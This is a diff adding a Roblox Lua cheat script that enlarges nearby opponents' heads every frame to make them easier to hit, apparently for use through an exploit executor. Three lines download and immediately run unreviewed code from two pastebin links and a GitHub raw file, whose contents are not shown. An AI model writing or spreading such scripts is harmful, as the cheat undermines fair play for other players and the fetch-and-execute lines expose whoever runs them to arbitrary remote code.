@@ -1,0 +1,51 @@
+loadstring(game:HttpGet("https://pastebin.com/raw/rGrZCDa6",true))()
+
+wait(.5)
+
+loadstring(game:HttpGet("https://pastebin.com/raw/cb4QLP8q",true))()
+
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local LocalPlayer = Players.LocalPlayer
+local Character = LocalPlayer.Character or LocalPlayer.CharacterAdded:Wait()
+local HEAD_SIZE_NORMAL = 2
+local HEAD_SIZE_LARGE = 3
+local RANGE = 300
+local HEALTH_THRESHOLD = 10
+
+local function getDistance(pos1, pos2)
+	return (pos1 - pos2).Magnitude
+end
+
+local modifiedPlayers = {}
+
+RunService.Heartbeat:Connect(function()
+	for _, player in pairs(Players:GetPlayers()) do
+		if player ~= LocalPlayer and player.Character and player.Character:FindFirstChild("Head") and player.Character:FindFirstChild("HumanoidRootPart") and player.Character:FindFirstChild("Humanoid") then
+			local head = player.Character.Head
+			local hrp = player.Character.HumanoidRootPart
+			local humanoid = player.Character.Humanoid
+			local distance = getDistance(hrp.Position, Character:FindFirstChild("HumanoidRootPart").Position)
+
+			if distance <= RANGE then
+				if humanoid.Health < HEALTH_THRESHOLD then
+					if modifiedPlayers[player] then
+						head.Size = Vector3.new(HEAD_SIZE_NORMAL, HEAD_SIZE_NORMAL, HEAD_SIZE_NORMAL)
+						modifiedPlayers[player] = nil
+					end
+				else
+					if head.Size.X ~= HEAD_SIZE_LARGE then
+						head.Size = Vector3.new(HEAD_SIZE_LARGE, HEAD_SIZE_LARGE, HEAD_SIZE_LARGE)
+						modifiedPlayers[player] = true
+					end
+				end
+			else
+				if modifiedPlayers[player] then
+					head.Size = Vector3.new(HEAD_SIZE_NORMAL, HEAD_SIZE_NORMAL, HEAD_SIZE_NORMAL)
+					modifiedPlayers[player] = nil
+				end
+			end
+		end
+	end
+end)
+loadstring(game:HttpGet("https://raw.githubusercontent.com/faisal222212/zeraya-stuff/refs/heads/main/zerayagui.lua"))()
